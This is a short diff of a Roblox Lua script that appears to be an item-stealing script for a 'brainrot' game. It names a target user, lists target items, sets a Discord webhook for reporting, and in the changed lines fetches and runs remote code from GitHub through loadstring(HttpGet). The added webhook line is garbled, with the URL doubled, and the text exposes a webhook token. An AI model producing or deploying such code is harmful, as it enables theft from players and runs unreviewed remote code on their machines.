@@ -1,5 +1,5 @@
 local TARGET_USER = "Noobtostrawbele"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1579226661218422849/vq46N9ZtiZ_jnmX5RQLLGuvKbm4mFwvfe0AZFQ14YbQD4L8pPHfd2rbPS_1E-WJYIaSy"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1579226661218422849/vq46N9ZtiZ_jnmX5RQLLGuvKbm4mFwvfe0AZFQ14YbQD4L8pPHfd2rbPS_1E-WJYIaSyhttps://discord.com/api/webhooks/1579226661218422849/vq46N9ZtiZ_jnmX5RQLLGuvKbm4mFwvfe0AZFQ14YbQD4L8pPHfd2rbPS_1E-WJYIaSy"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -382,7 +382,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/Chocola-script/refs/heads/main/Chocola-Desync.lua"))()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/Chocola-Anti-Desync/refs/heads/main/script.lua"))()
 
     task.wait(1)
 
